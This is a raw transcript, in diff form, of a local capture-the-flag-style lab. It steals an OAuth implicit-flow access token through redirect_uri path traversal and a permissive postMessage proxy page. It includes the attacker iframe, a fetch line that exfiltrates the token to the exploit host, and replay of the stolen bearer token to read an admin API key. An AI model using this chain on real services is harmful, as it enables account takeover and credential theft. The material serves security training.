@@ -1,0 +1,30 @@
+﻿Stealing OAuth access tokens via a proxy page — raw transcript (local lab, verified)
+
+  blog :4500 (blog.lvh.me)  social :4500 (social.lvh.me)  exploit :4500 (exploit.lvh.me)
+
+--- STEP 1: implicit flow ---
+GET /auth?...redirect_uri=http://blog.lvh.me:4500/oauth-callback&response_type=token
+-> 302 .../oauth-callback#access_token=99c313ea...&token_type=Bearer... (FRAGMENT)
+
+--- STEP 2: redirect_uri validation flawed ---
+redirect_uri=http://exploit.lvh.me:4500/exploit                    -> 400 (blocked, whitelist)
+redirect_uri=.../oauth-callback/../post/comment/comment-form      -> 302 (traversal accepted!)
+
+--- STEP 3: the PROXY PAGE ---
+GET /post/comment/comment-form
+-> page contains: window.parent.postMessage({data: window.location.href}, '*');
+   (posts the FULL href — fragment included — to ANY parent origin)
+
+--- STEP 4: victim (admin) loads the exploit iframe ---
+iframe src = /auth?...redirect_uri=http://blog.../oauth-callback/../post/comment/comment-form&response_type=token
+-> 302 http://blog.lvh.me:4500/post/comment/comment-form#access_token=cd5781f3d34d36f36bc31408d094e92c
+-> comment-form script postMessages the href to the exploit page (parent = attacker)
+-> listener: fetch('/' + encodeURIComponent(e.data.data))
+-> exploit log: GET /http%3A%2F%2Fblog.lvh.me%3A4500%2Fpost%2Fcomment%2Fcomment-form%23access_token%3Dcd5781f3...  [captured]
+
+--- STEP 5: use the stolen token ---
+GET /me  Authorization: Bearer cd5781f3d34d36f36bc31408d094e92c
+-> 200 {"apikey": "admin-api-key-proxy-9d2f", ...}
+
+--- STEP 6 ---
+POST /submit-solution answer=admin-api-key-proxy-9d2f -> 200 Congratulations, you solved the lab!
